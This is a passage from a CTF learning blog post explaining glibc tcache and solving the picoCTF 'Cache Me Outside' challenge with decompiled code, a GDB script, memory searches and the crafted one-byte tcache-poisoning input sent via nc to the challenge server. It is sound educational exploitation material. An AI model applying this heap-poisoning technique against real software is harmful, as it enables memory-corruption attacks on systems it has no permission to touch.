+  local_88[<span style="color:var(--astro-code-token-constant)">1</span>] <span style="color:var(--astro-code-token-keyword)">=</span> <span style="color:var(--astro-code-token-keyword)">0x</span><span style="color:var(--astro-code-token-constant)">276e6f7720736968</span>;
+  local_88[<span style="color:var(--astro-code-token-constant)">2</span>] <span style="color:var(--astro-code-token-keyword)">=</span> <span style="color:var(--astro-code-token-keyword)">0x</span><span style="color:var(--astro-code-token-constant)">7920706c65682074</span>;
+  <span style="color:var(--astro-code-token-keyword)">*</span>(undefined4 <span style="color:var(--astro-code-token-keyword)">*</span>)(local_88 <span style="color:var(--astro-code-token-keyword)">+</span> <span style="color:var(--astro-code-token-constant)">3</span>) <span style="color:var(--astro-code-token-keyword)">=</span> <span style="color:var(--astro-code-token-keyword)">0x</span><span style="color:var(--astro-code-token-constant)">203a756f</span>;
+  <span style="color:var(--astro-code-token-keyword)">*</span>(undefined <span style="color:var(--astro-code-token-keyword)">*</span>)((<span style="color:var(--astro-code-token-keyword)">long</span>)local_88 <span style="color:var(--astro-code-token-keyword)">+</span> <span style="color:var(--astro-code-token-keyword)">0x</span><span style="color:var(--astro-code-token-constant)">1c</span>) <span style="color:var(--astro-code-token-keyword)">=</span> <span style="color:var(--astro-code-token-constant)">0</span>;
+  <span style="color:var(--astro-code-token-function)">strcat</span>((<span style="color:var(--astro-code-token-keyword)">char</span> <span style="color:var(--astro-code-token-keyword)">*</span>)local_88<span style="color:var(--astro-code-token-punctuation)">,</span>(<span style="color:var(--astro-code-token-keyword)">char</span> <span style="color:var(--astro-code-token-keyword)">*</span>)<span style="color:var(--astro-code-token-keyword)">&amp;</span>local_78);
+  <span style="color:var(--astro-code-token-function)">free</span>(local_98);
+  <span style="color:var(--astro-code-token-function)">free</span>(local_88);
+  local_a8 <span style="color:var(--astro-code-token-keyword)">=</span> <span style="color:var(--astro-code-token-constant)">0</span>;
+  local_a9 <span style="color:var(--astro-code-token-keyword)">=</span> <span style="color:var(--astro-code-token-constant)">0</span>;
+
+  <span style="color:var(--astro-code-token-function)">puts</span>(<span style="color:var(--astro-code-token-string-expression)">"You may edit one byte in the program."</span>);
+  <span style="color:var(--astro-code-token-function)">printf</span>(<span style="color:var(--astro-code-token-string-expression)">"Address: "</span>);
+  <span style="color:var(--astro-code-token-function)">__isoc99_scanf</span>(<span style="color:var(--astro-code-token-keyword)">&amp;</span>DAT_00400b48<span style="color:var(--astro-code-token-punctuation)">,</span><span style="color:var(--astro-code-token-keyword)">&amp;</span>local_a8);
+  <span style="color:var(--astro-code-token-function)">printf</span>(<span style="color:var(--astro-code-token-string-expression)">"Value: "</span>);
+  <span style="color:var(--astro-code-token-function)">__isoc99_scanf</span>(<span style="color:var(--astro-code-token-keyword)">&amp;</span>DAT_00400b53<span style="color:var(--astro-code-token-punctuation)">,</span><span style="color:var(--astro-code-token-keyword)">&amp;</span>local_a9);
+  <span style="color:var(--astro-code-token-keyword)">*</span>(undefined <span style="color:var(--astro-code-token-keyword)">*</span>)((<span style="color:var(--astro-code-token-keyword)">long</span>)local_a8 <span style="color:var(--astro-code-token-keyword)">+</span> (<span style="color:var(--astro-code-token-keyword)">long</span>)local_a0) <span style="color:var(--astro-code-token-keyword)">=</span> local_a9;
+  local_80 <span style="color:var(--astro-code-token-keyword)">=</span> <span style="color:var(--astro-code-token-function)">malloc</span>(<span style="color:var(--astro-code-token-keyword)">0x</span><span style="color:var(--astro-code-token-constant)">80</span>);
+  <span style="color:var(--astro-code-token-function)">puts</span>((<span style="color:var(--astro-code-token-keyword)">char</span> <span style="color:var(--astro-code-token-keyword)">*</span>)((<span style="color:var(--astro-code-token-keyword)">long</span>)local_80 <span style="color:var(--astro-code-token-keyword)">+</span> <span style="color:var(--astro-code-token-keyword)">0x</span><span style="color:var(--astro-code-token-constant)">10</span>));
+</code></pre>
+<p>At this point, we already know that the variable stored on the Heap at <code>strcat((char *)local_98,local_58);</code> contains the contents read from <code>flag.txt</code>.</p>
+<p>So in the end, if we can somehow read data from this Heap region, it looks like we can recover the flag.</p>
+<p>Therefore, I decided to examine how the Heap actually behaves.</p>
+<p>From the contents of the Makefile included with the challenge, we can see that PIE is disabled.</p>
+<pre class="astro-code" data-language="bash" tabindex="0"><code class="language-bash"><span style="color:var(--astro-code-token-function)">gcc</span> <span style="color:var(--astro-code-token-string)">-Xlinker</span> <span style="color:var(--astro-code-token-string)">-rpath=./</span> <span style="color:var(--astro-code-token-string)">-Wall</span> <span style="color:var(--astro-code-token-string)">-m64</span> <span style="color:var(--astro-code-token-string)">-pedantic</span> <span style="color:var(--astro-code-token-string)">-no-pie</span> <span style="color:var(--astro-code-token-string)">--std=gnu99</span> <span style="color:var(--astro-code-token-string)">-o</span> <span style="color:var(--astro-code-token-string)">heapedit</span> <span style="color:var(--astro-code-token-string)">heapedit.c</span>
+</code></pre>
+<p>From this, ASLR should not affect the binary itself, and the runtime addresses are expected to remain the same each time.</p>
+<p>Next, I used the following script to run GDB and inspect the addresses and contents of each Heap chunk.</p>
+<pre class="astro-code" data-language="python" tabindex="0"><code class="language-python"><span style="color:var(--astro-code-token-comment)"># gdb -x run.py</span>
+<span style="color:var(--astro-code-token-keyword)">import</span> gdb
+
+BIN <span style="color:var(--astro-code-token-keyword)">=</span> <span style="color:var(--astro-code-token-string-expression)">"heapedit_patched"</span>
+gdb<span style="color:var(--astro-code-token-punctuation)">.</span><span style="color:var(--astro-code-token-function)">execute</span><span style="color:var(--astro-code-token-punctuation)">(</span><span style="color:var(--astro-code-token-string-expression)">'file </span><span style="color:var(--astro-code-token-constant)">{}</span><span style="color:var(--astro-code-token-string-expression)">'</span><span style="color:var(--astro-code-token-punctuation)">.</span><span style="color:var(--astro-code-token-function)">format</span><span style="color:var(--astro-code-token-punctuation)">(BIN))</span>
+gdb<span style="color:var(--astro-code-token-punctuation)">.</span><span style="color:var(--astro-code-token-function)">execute</span><span style="color:var(--astro-code-token-punctuation)">(</span><span style="color:var(--astro-code-token-string-expression)">'b *</span><span style="color:var(--astro-code-token-constant)">{}</span><span style="color:var(--astro-code-token-string-expression)">'</span><span style="color:var(--astro-code-token-punctuation)">.</span><span style="color:var(--astro-code-token-function)">format</span><span style="color:var(--astro-code-token-punctuation)">(</span><span style="color:var(--astro-code-token-string-expression)">"0x4008c3"</span><span style="color:var(--astro-code-token-punctuation)">))</span>
+gdb<span style="color:var(--astro-code-token-punctuation)">.</span><span style="color:var(--astro-code-token-function)">execute</span><span style="color:var(--astro-code-token-punctuation)">(</span><span style="color:var(--astro-code-token-string-expression)">'b *</span><span style="color:var(--astro-code-token-constant)">{}</span><span style="color:var(--astro-code-token-string-expression)">'</span><span style="color:var(--astro-code-token-punctuation)">.</span><span style="color:var(--astro-code-token-function)">format</span><span style="color:var(--astro-code-token-punctuation)">(</span><span style="color:var(--astro-code-token-string-expression)">"0x40094a"</span><span style="color:var(--astro-code-token-punctuation)">))</span>
+gdb<span style="color:var(--astro-code-token-punctuation)">.</span><span style="color:var(--astro-code-token-function)">execute</span><span style="color:var(--astro-code-token-punctuation)">(</span><span style="color:var(--astro-code-token-string-expression)">'b *</span><span style="color:var(--astro-code-token-constant)">{}</span><span style="color:var(--astro-code-token-string-expression)">'</span><span style="color:var(--astro-code-token-punctuation)">.</span><span style="color:var(--astro-code-token-function)">format</span><span style="color:var(--astro-code-token-punctuation)">(</span><span style="color:var(--astro-code-token-string-expression)">"0x400966"</span><span style="color:var(--astro-code-token-punctuation)">))</span>
+gdb<span style="color:var(--astro-code-token-punctuation)">.</span><span style="color:var(--astro-code-token-function)">execute</span><span style="color:var(--astro-code-token-punctuation)">(</span><span style="color:var(--astro-code-token-string-expression)">'b *</span><span style="color:var(--astro-code-token-constant)">{}</span><span style="color:var(--astro-code-token-string-expression)">'</span><span style="color:var(--astro-code-token-punctuation)">.</span><span style="color:var(--astro-code-token-function)">format</span><span style="color:var(--astro-code-token-punctuation)">(</span><span style="color:var(--astro-code-token-string-expression)">"0x400a4f"</span><span style="color:var(--astro-code-token-punctuation)">))</span>
+gdb<span style="color:var(--astro-code-token-punctuation)">.</span><span style="color:var(--astro-code-token-function)">execute</span><span style="color:var(--astro-code-token-punctuation)">(</span><span style="color:var(--astro-code-token-string-expression)">'b *</span><span style="color:var(--astro-code-token-constant)">{}</span><span style="color:var(--astro-code-token-string-expression)">'</span><span style="color:var(--astro-code-token-punctuation)">.</span><span style="color:var(--astro-code-token-function)">format</span><span style="color:var(--astro-code-token-punctuation)">(</span><span style="color:var(--astro-code-token-string-expression)">"0x400a75"</span><span style="color:var(--astro-code-token-punctuation)">))</span>
+gdb<span style="color:var(--astro-code-token-punctuation)">.</span><span style="color:var(--astro-code-token-function)">execute</span><span style="color:var(--astro-code-token-punctuation)">(</span><span style="color:var(--astro-code-token-string-expression)">'run &lt; input'</span><span style="color:var(--astro-code-token-punctuation)">)</span>
+
+h <span style="color:var(--astro-code-token-keyword)">=</span> []
+i <span style="color:var(--astro-code-token-keyword)">=</span> gdb<span style="color:var(--astro-code-token-punctuation)">.</span><span style="color:var(--astro-code-token-function)">inferiors</span><span style="color:var(--astro-code-token-punctuation)">()</span>[<span style="color:var(--astro-code-token-constant)">0</span>]
+<span style="color:var(--astro-code-token-keyword)">for</span> k <span style="color:var(--astro-code-token-keyword)">in</span> <span style="color:var(--astro-code-token-function)">range</span><span style="color:var(--astro-code-token-punctuation)">(</span><span style="color:var(--astro-code-token-constant)">9</span><span style="color:var(--astro-code-token-punctuation)">):</span>
+    reg <span style="color:var(--astro-code-token-keyword)">=</span> <span style="color:var(--astro-code-token-constant)">int</span><span style="color:var(--astro-code-token-punctuation)">(gdb.</span><span style="color:var(--astro-code-token-function)">parse_and_eval</span><span style="color:var(--astro-code-token-punctuation)">(</span><span style="color:var(--astro-code-token-string-expression)">"$rax"</span><span style="color:var(--astro-code-token-punctuation)">))</span>
+    h<span style="color:var(--astro-code-token-punctuation)">.</span><span style="color:var(--astro-code-token-function)">append</span><span style="color:var(--astro-code-token-punctuation)">(reg)</span>
+    gdb<span style="color:var(--astro-code-token-punctuation)">.</span><span style="color:var(--astro-code-token-function)">execute</span><span style="color:var(--astro-code-token-punctuation)">(</span><span style="color:var(--astro-code-token-string-expression)">"continue"</span><span style="color:var(--astro-code-token-punctuation)">)</span>
+
+<span style="color:var(--astro-code-token-function)">print</span><span style="color:var(--astro-code-token-punctuation)">(h)</span>
+<span style="color:var(--astro-code-token-keyword)">for</span> a <span style="color:var(--astro-code-token-keyword)">in</span> h<span style="color:var(--astro-code-token-punctuation)">:</span>
+    <span style="color:var(--astro-code-token-function)">print</span><span style="color:var(--astro-code-token-punctuation)">(</span><span style="color:var(--astro-code-token-function)">hex</span><span style="color:var(--astro-code-token-punctuation)">(a), end</span><span style="color:var(--astro-code-token-keyword)">=</span><span style="color:var(--astro-code-token-string-expression)">"  "</span><span style="color:var(--astro-code-token-punctuation)">)</span>
+    mem <span style="color:var(--astro-code-token-keyword)">=</span> i<span style="color:var(--astro-code-token-punctuation)">.</span><span style="color:var(--astro-code-token-function)">read_memory</span><span style="color:var(--astro-code-token-punctuation)">(a, </span><span style="color:var(--astro-code-token-keyword)">0x</span><span style="color:var(--astro-code-token-constant)">30</span><span style="color:var(--astro-code-token-punctuation)">)</span>
+    <span style="color:var(--astro-code-token-function)">print</span><span style="color:var(--astro-code-token-punctuation)">(mem.</span><span style="color:var(--astro-code-token-function)">tobytes</span><span style="color:var(--astro-code-token-punctuation)">())</span>
+
+gdb<span style="color:var(--astro-code-token-punctuation)">.</span><span style="color:var(--astro-code-token-function)">execute</span><span style="color:var(--astro-code-token-punctuation)">(</span><span style="color:var(--astro-code-token-string-expression)">'quit'</span><span style="color:var(--astro-code-token-punctuation)">)</span>
+</code></pre>
+<p>From top to bottom, they were arranged as follows, and we can see that the flag text is embedded in each Heap chunk.</p>
+<p><img src="/media/2022-07-06-ctf-learning-heap/image-20220710150640402.png" alt="image-20220710150640402"></p>
+<p>We can also see that the addresses returned by the 8th and 9th <code>malloc</code> are identical.</p>
+<p>I then checked what was happening here.</p>
+<pre class="astro-code" data-language="c" tabindex="0"><code class="language-c">local_98 <span style="color:var(--astro-code-token-keyword)">=</span> (undefined8 <span style="color:var(--astro-code-token-keyword)">*</span>)<span style="color:var(--astro-code-token-function)">malloc</span>(<span style="color:var(--astro-code-token-keyword)">0x</span><span style="color:var(--astro-code-token-constant)">80</span>)<span style="color:var(--astro-code-token-comment)"> // The flag is stored here</span>
+local_88 <span style="color:var(--astro-code-token-keyword)">=</span> (undefined8 <span style="color:var(--astro-code-token-keyword)">*</span>)<span style="color:var(--astro-code-token-function)">malloc</span>(<span style="color:var(--astro-code-token-keyword)">0x</span><span style="color:var(--astro-code-token-constant)">80</span>)<span style="color:var(--astro-code-token-comment)"> // A dummy string is stored here</span>
+
+<span style="color:var(--astro-code-token-comment)">// free() links them into tcache in the order local_88 -&gt; local_98</span>
+<span style="color:var(--astro-code-token-function)">free</span>(local_98);
+<span style="color:var(--astro-code-token-function)">free</span>(local_88);
+
+<span style="color:var(--astro-code-token-comment)">// Allocate from tcache and print the contents (normally the dummy string is displayed)</span>
+local_80 <span style="color:var(--astro-code-token-keyword)">=</span> <span style="color:var(--astro-code-token-function)">malloc</span>(<span style="color:var(--astro-code-token-keyword)">0x</span><span style="color:var(--astro-code-token-constant)">80</span>);
+<span style="color:var(--astro-code-token-function)">puts</span>((<span style="color:var(--astro-code-token-keyword)">char</span> <span style="color:var(--astro-code-token-keyword)">*</span>)((<span style="color:var(--astro-code-token-keyword)">long</span>)local_80 <span style="color:var(--astro-code-token-keyword)">+</span> <span style="color:var(--astro-code-token-keyword)">0x</span><span style="color:var(--astro-code-token-constant)">10</span>))
+</code></pre>
+<p>From the above, it seems that if we can reference the chunk for <code>local_98</code>, which is linked into tcache, we can recover the flag.</p>
+<p>As mentioned above, when allocating Heap from tcache, <code>tcache_get</code> is used.</p>
+<p>In other words, the chunk returned by <code>malloc()</code> becomes the head of <code>tcache-&gt;entries[tc_idx]</code>.</p>
+<pre class="astro-code" data-language="c" tabindex="0"><code class="language-c"><span style="color:var(--astro-code-token-comment)">/* Caller must ensure that we know tc_idx is valid and there's</span>
+<span style="color:var(--astro-code-token-comment)">   available chunks to remove.  */</span>
+<span style="color:var(--astro-code-token-keyword)">static</span> __always_inline <span style="color:var(--astro-code-token-keyword)">void</span> <span style="color:var(--astro-code-token-keyword)">*</span>
+<span style="color:var(--astro-code-token-function)">tcache_get</span> (<span style="color:var(--astro-code-token-keyword)">size_t</span> tc_idx)
+{
+  tcache_entry <span style="color:var(--astro-code-token-keyword)">*</span>e <span style="color:var(--astro-code-token-keyword)">=</span> <span style="color:var(--astro-code-token-constant)">tcache</span><span style="color:var(--astro-code-token-punctuation)">-&gt;</span>entries[tc_idx];
+  <span style="color:var(--astro-code-token-keyword)">if</span> (<span style="color:var(--astro-code-token-function)">__glibc_unlikely (</span><span style="color:var(--astro-code-token-keyword)">!</span><span style="color:var(--astro-code-token-function)">aligned_OK (e))</span>)
+    <span style="color:var(--astro-code-token-function)">malloc_printerr (</span><span style="color:var(--astro-code-token-string-expression)">"malloc(): unaligned tcache chunk detected"</span><span style="color:var(--astro-code-token-function)">)</span>;
+  <span style="color:var(--astro-code-token-constant)">tcache</span><span style="color:var(--astro-code-token-punctuation)">-&gt;</span>entries[tc_idx] <span style="color:var(--astro-code-token-keyword)">=</span> <span style="color:var(--astro-code-token-function)">REVEAL_PTR (</span><span style="color:var(--astro-code-token-constant)">e</span><span style="color:var(--astro-code-token-punctuation)">-&gt;</span><span style="color:var(--astro-code-token-function)">next)</span>;
+  <span style="color:var(--astro-code-token-keyword)">--</span>(<span style="color:var(--astro-code-token-constant)">tcache</span><span style="color:var(--astro-code-token-punctuation)">-&gt;</span>counts[tc_idx]);
+  <span style="color:var(--astro-code-token-constant)">e</span><span style="color:var(--astro-code-token-punctuation)">-&gt;</span>key <span style="color:var(--astro-code-token-keyword)">=</span> <span style="color:var(--astro-code-token-constant)">0</span>;
+  <span style="color:var(--astro-code-token-keyword)">return</span> (<span style="color:var(--astro-code-token-keyword)">void</span> <span style="color:var(--astro-code-token-keyword)">*</span>) e;
+}
+</code></pre>
+<p>From this, we can see that the address we need to overwrite to recover the flag is the address of <code>tcache-&gt;entries[tc_idx]</code>, and the value we need to write there is <code>tcache-&gt;entries[tc_idx]-&gt;next</code>.</p>
+<p>So I recovered the flag with the following steps.</p>
+<ol>
+<li>Obtain the address of <code>tcache-&gt;entries[tc_idx]</code></li>
+<li>Determine the address of <code>tcache-&gt;entries[tc_idx]-&gt;next</code></li>
+<li>Overwrite <code>tcache-&gt;entries[tc_idx]</code> with <code>tcache-&gt;entries[tc_idx]-&gt;next</code></li>
+</ol>
+<p>First, to find the address of <code>tcache-&gt;entries[tc_idx]</code>, since PIE is disabled it is expected not to change from the address returned by the final <code>malloc()</code>.</p>
+<p>Therefore, I used gdb-peda to search for <code>0x603890</code>, the address of the chunk that the final <code>malloc()</code> obtains from tcache.</p>
+<p>As a result, I found that <code>0x602088</code> is (probably) the address of <code>tcache-&gt;entries</code>, and <code>0x603800</code> is the chunk containing the flag.</p>
+<pre class="astro-code" data-language="bash" tabindex="0"><code class="language-bash"><span style="color:var(--astro-code-token-function)">$</span> <span style="color:var(--astro-code-token-string)">searchmem</span> <span style="color:var(--astro-code-token-constant)">0x603890</span>
+<span style="color:var(--astro-code-token-function)">Searching</span> <span style="color:var(--astro-code-token-string)">for</span> <span style="color:var(--astro-code-token-string-expression)">'0x603890'</span> <span style="color:var(--astro-code-token-string)">in:</span> <span style="color:var(--astro-code-token-string)">None</span> <span style="color:var(--astro-code-token-string)">ranges</span>
+<span style="color:var(--astro-code-token-function)">Found</span> <span style="color:var(--astro-code-token-constant)">3</span> <span style="color:var(--astro-code-token-string)">results,</span> <span style="color:var(--astro-code-token-string)">display</span> <span style="color:var(--astro-code-token-string)">max</span> <span style="color:var(--astro-code-token-constant)">3</span> <span style="color:var(--astro-code-token-string)">items:</span>
+ [heap] <span style="color:var(--astro-code-token-function)">:</span> <span style="color:var(--astro-code-token-constant)">0x602088</span> <span style="color:var(--astro-code-token-string)">--</span><span style="color:var(--astro-code-token-keyword)">&gt;</span> <span style="color:var(--astro-code-token-constant)">0x603890</span> <span style="color:var(--astro-code-token-string)">--</span><span style="color:var(--astro-code-token-keyword)">&gt;</span> <span style="color:var(--astro-code-token-constant)">0x603800</span> <span style="color:var(--astro-code-token-string)">--</span><span style="color:var(--astro-code-token-keyword)">&gt;</span> <span style="color:var(--astro-code-token-constant)">0x0</span> 
+[stack] <span style="color:var(--astro-code-token-function)">:</span> 0x7fffffffda30 --<span style="color:var(--astro-code-token-keyword)">&gt;</span> 0x603890 --<span style="color:var(--astro-code-token-keyword)">&gt;</span> 0x603800 --<span style="color:var(--astro-code-token-keyword)">&gt;</span> 0x0 
+[stack] <span style="color:var(--astro-code-token-function)">:</span> 0x7fffffffde10 --<span style="color:var(--astro-code-token-keyword)">&gt;</span> 0x603890 --<span style="color:var(--astro-code-token-keyword)">&gt;</span> 0x603800 --<span style="color:var(--astro-code-token-keyword)">&gt;</span> 0x0
+</code></pre>
+<p>We can indeed confirm that the flag is stored at <code>0x603800</code>.</p>
+<pre class="astro-code" data-language="bash" tabindex="0"><code class="language-bash"><span style="color:var(--astro-code-token-function)">$</span> <span style="color:var(--astro-code-token-string)">x/s</span> <span style="color:var(--astro-code-token-string)">0x603800+0x8</span>
+<span style="color:var(--astro-code-token-function)">0x603808:</span>       <span style="color:var(--astro-code-token-string-expression)">"! Your flag is: picoCTF{testflag}\n"</span>
+</code></pre>
+<p>From here, the address we want to overwrite is <code>0x602088</code>, and it looks like we can recover the flag by changing the value at this address to <code>0x603800</code>.</p>
+<p>The address overwrite is performed here.</p>
+<pre class="astro-code" data-language="c" tabindex="0"><code class="language-c">  <span style="color:var(--astro-code-token-function)">puts</span>(<span style="color:var(--astro-code-token-string-expression)">"You may edit one byte in the program."</span>);
+  <span style="color:var(--astro-code-token-function)">printf</span>(<span style="color:var(--astro-code-token-string-expression)">"Address: "</span>);
+  <span style="color:var(--astro-code-token-function)">__isoc99_scanf</span>(<span style="color:var(--astro-code-token-keyword)">&amp;</span>DAT_00400b48<span style="color:var(--astro-code-token-punctuation)">,</span><span style="color:var(--astro-code-token-keyword)">&amp;</span>local_a8);
+  <span style="color:var(--astro-code-token-function)">printf</span>(<span style="color:var(--astro-code-token-string-expression)">"Value: "</span>);
+  <span style="color:var(--astro-code-token-function)">__isoc99_scanf</span>(<span style="color:var(--astro-code-token-keyword)">&amp;</span>DAT_00400b53<span style="color:var(--astro-code-token-punctuation)">,</span><span style="color:var(--astro-code-token-keyword)">&amp;</span>local_a9);
+  <span style="color:var(--astro-code-token-keyword)">*</span>(undefined <span style="color:var(--astro-code-token-keyword)">*</span>)((<span style="color:var(--astro-code-token-keyword)">long</span>)local_a8 <span style="color:var(--astro-code-token-keyword)">+</span> (<span style="color:var(--astro-code-token-keyword)">long</span>)local_a0) <span style="color:var(--astro-code-token-keyword)">=</span> local_a9;
+</code></pre>
+<p><code>local_a0</code> contains <code>0x6034a0</code>, so by entering <code>0x602088-0x6034a0 = -5144</code>, we can tamper with <code>0x602088</code>.</p>
+<p>So by giving <code>-5144</code> as the first input and <code>\x00\x38\x60\x00</code> as the second input, we can poison tcache and recover the flag.</p>
+<pre class="astro-code" data-language="bash" tabindex="0"><code class="language-bash"><span style="color:var(--astro-code-token-function)">$</span> <span style="color:var(--astro-code-token-string)">python</span> <span style="color:var(--astro-code-token-string)">-c</span> <span style="color:var(--astro-code-token-string-expression)">'import sys; sys.stdout.buffer.write(b"-5144\n" + b"\x00\x38\x60\x00")'</span> <span style="color:var(--astro-code-token-keyword)">&gt;</span> <span style="color:var(--astro-code-token-string)">input</span>
+
+<span style="color:var(--astro-code-token-function)">$</span> <span style="color:var(--astro-code-token-string)">./heapedit_patched</span> <span style="color:var(--astro-code-token-keyword)">&lt;</span> <span style="color:var(--astro-code-token-string)">input</span> 
+<span style="color:var(--astro-code-token-function)">You</span> <span style="color:var(--astro-code-token-string)">may</span> <span style="color:var(--astro-code-token-string)">edit</span> <span style="color:var(--astro-code-token-string)">one</span> <span style="color:var(--astro-code-token-string)">byte</span> <span style="color:var(--astro-code-token-string)">in</span> <span style="color:var(--astro-code-token-string)">the</span> <span style="color:var(--astro-code-token-string)">program.</span>
+<span style="color:var(--astro-code-token-function)">Address:</span> <span style="color:var(--astro-code-token-string)">Value:</span> <span style="color:var(--astro-code-token-string)">lag</span> <span style="color:var(--astro-code-token-string)">is:</span> <span style="color:var(--astro-code-token-string)">picoCTF{testflag}</span>
+</code></pre>
+<p>Finally, by sending this input to the remote server, I was able to recover the flag.</p>
+<pre class="astro-code" data-language="bash" tabindex="0"><code class="language-bash"><span style="color:var(--astro-code-token-function)">$</span> <span style="color:var(--astro-code-token-string)">nc</span> <span style="color:var(--astro-code-token-string)">mercury.picoctf.net</span> <span style="color:var(--astro-code-token-constant)">17612</span> <span style="color:var(--astro-code-token-keyword)">&lt;</span> <span style="color:var(--astro-code-token-string)">input</span> 
+<span style="color:var(--astro-code-token-function)">You</span> <span style="color:var(--astro-code-token-string)">may</span> <span style="color:var(--astro-code-token-string)">edit</span> <span style="color:var(--astro-code-token-string)">one</span> <span style="color:var(--astro-code-token-string)">byte</span> <span style="color:var(--astro-code-token-string)">in</span> <span style="color:var(--astro-code-token-string)">the</span> <span style="color:var(--astro-code-token-string)">program.</span>
+<span style="color:var(--astro-code-token-function)">Address:</span> <span style="color:var(--astro-code-token-string)">Value:</span> <span style="color:var(--astro-code-token-string)">lag</span> <span style="color:var(--astro-code-token-string)">is:</span> <span style="color:var(--astro-code-token-string)">picoCTF{</span> <span style="color:var(--astro-code-token-string)">XXXXXXXXXXXXXXXXXXXX</span> <span style="color:var(--astro-code-token-string)">}</span>
+</code></pre>
+<p>Reference: <a href="https://cashitsuki.com/posts/2021-12-24-picoCTF-Cache-Me-Outside-writeup/">picoCTF "Cache Me Outside" writeup</a></p>
+<h2 id="summary">Summary</h2>
+<p>Heap is really hard...</p>
+<h2 id="references">References</h2>
+<ul>
+<li>
+<p><a href="https://amzn.to/3AEtVa7">詳解セキュリティコンテスト</a></p>
+</li>
+<li>
+<p><a href="https://heap-exploitation.dhavalkapil.com/diving_into_glibc_heap/bins_chunks">Bins and Chunks - heap-exploitation</a></p>
+</li>
+</ul>
+</div><section class="comments" aria-labelledby="comments-title" data-astro-cid-nuen6n26><div class="comments-heading" data-astro-cid-nuen6n26><h2 id="comments-title" data-astro-cid-nuen6n26><svg xmlns="http://www.w3.org/2000/svg" width="21" height="21" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" class="lucide lucide-message-square" aria-hidden="true" data-astro-cid-nuen6n26="true"><path d="M22 17a2 2 0 0 1-2 2H6.828a2 2 0 0 0-1.414.586l-2.202 2.202A.71.71 0 0 1 2 21.286V5a2 2 0 0 1 2-2h16a2 2 0 0 1 2 2z"></path></svg>Comments</h2><a href="https://github.com/kash1064/Kaeru-no-Himitsukichi-Public/discussions" lang="en" data-astro-cid-nuen6n26>GitHub Discussions <svg xmlns="http://www.w3.org/2000/svg" width="15" height="15" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" class="lucide lucide-arrow-up-right" aria-hidden="true" data-astro-cid-nuen6n26="true"><path d="M7 7h10v10"></path><path d="M7 17 17 7"></path></svg></a></div><p data-astro-cid-nuen6n26>Sign in with GitHub to comment.</p><div id="comments" class="giscus" data-repo="kash1064/Kaeru-no-Himitsukichi-Public" data-repo-id="R_kgDOIVBBDA" data-category="Announcements" data-category-id="DIC_kwDOIVBBDM4C7HMf" data-mapping="specific" data-term="ctf-learning-heap-en" data-strict="1" data-lang="en" data-reactions-enabled="1" data-emit-metadata="0" data-input-position="top" data-loading="lazy" data-astro-cid-nuen6n26></div></section><script type="module">var e=document.documentElement,t=`https://giscus.app`,n=()=>e.dataset.theme===`dark`?`dark_dimmed`:`light`;document.querySelectorAll(`.comments .giscus`).forEach(r=>{function i(){r.querySelector(`iframe`)?.contentWindow?.postMessage({giscus:{setConfig:{theme:n()}}},t)}function a(n){n.origin===t&&n.data?.giscus?.resizeHeight&&n.source===r.querySelector(`iframe`)?.contentWindow&&(window.removeEventListener(`message`,a),i(),new MutationObserver(i).observe(e,{attributeFilter:[`data-theme`]}))}window.addEventListener(`message`,a);let o=document.createElement(`script`);o.src=t+`/client.js`,o.async=!0,o.crossOrigin=`anonymous`,Object.assign(o.dataset,r.dataset,{theme:n()}),o.onerror=()=>{window.removeEventListener(`message`,a),r.textContent=e.lang===`en`?`Could not load comments.`:`コメントを読み込めませんでした。`},r.after(o)});</script></article></main><footer class="site-footer" data-astro-cid-nns7i3if><div class="wrap" data-astro-cid-nns7i3if><section class="footer-profile" aria-label="About the author" data-astro-cid-nns7i3if><img class="site-icon" src="/icon.png" width="88" height="88" alt="" loading="lazy" data-astro-cid-nns7i3if><div class="identity" data-astro-cid-nns7i3if><h2 lang="ja" data-astro-cid-nns7i3if>かしわば</h2><span data-astro-cid-nns7i3if>@kash1064</span></div><p data-astro-cid-nns7i3if>I used to work in reverse engineering. Now I’m exploring local LLMs. I’m a fan of WinDbg and antivirus software.</p><a class="more" href="/about/" lang="en" data-astro-cid-nns7i3if>Profile <svg xmlns="http://www.w3.org/2000/svg" width="16" height="16" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" class="lucide lucide-arrow-right" aria-hidden="true" data-astro-cid-nns7i3if="true"><path d="M5 12h14"></path><path d="m12 5 7 7-7 7"></path></svg></a></section><nav class="footer-links" aria-label="Links" lang="en" data-astro-cid-nns7i3if><h2 data-astro-cid-nns7i3if>Links</h2><a href="https://github.com/kash1064" rel="me" data-astro-cid-nns7i3if>GitHub <svg xmlns="http://www.w3.org/2000/svg" width="16" height="16" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" class="lucide lucide-arrow-up-right" aria-hidden="true" data-astro-cid-nns7i3if="true"><path d="M7 7h10v10"></path><path d="M7 17 17 7"></path></svg></a><a href="https://x.com/kash1064" rel="me" data-astro-cid-nns7i3if>X <svg xmlns="http://www.w3.org/2000/svg" width="16" height="16" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" class="lucide lucide-arrow-up-right" aria-hidden="true" data-astro-cid-nns7i3if="true"><path d="M7 7h10v10"></path><path d="M7 17 17 7"></path></svg></a><a href="/rss.xml" data-astro-cid-nns7i3if>RSS <svg xmlns="http://www.w3.org/2000/svg" width="15" height="15" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" class="lucide lucide-rss" aria-hidden="true" data-astro-cid-nns7i3if="true"><path d="M4 11a9 9 0 0 1 9 9"></path><path d="M4 4a16 16 0 0 1 16 16"></path><circle cx="5" cy="19" r="1"></circle></svg></a></nav><div class="footer-base" data-astro-cid-nns7i3if><a href="/" class="copyright" lang="ja" data-astro-cid-nns7i3if>© 2026 かえるのひみつきち</a><a href="#top" lang="en" data-astro-cid-nns7i3if>Back to top <svg xmlns="http://www.w3.org/2000/svg" width="15" height="15" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" class="lucide lucide-arrow-up" aria-hidden="true" data-astro-cid-nns7i3if="true"><path d="m5 12 7-7 7 7"></path><path d="M12 19V5"></path></svg></a></div></div></footer><dialog id="search" aria-label="Search articles" 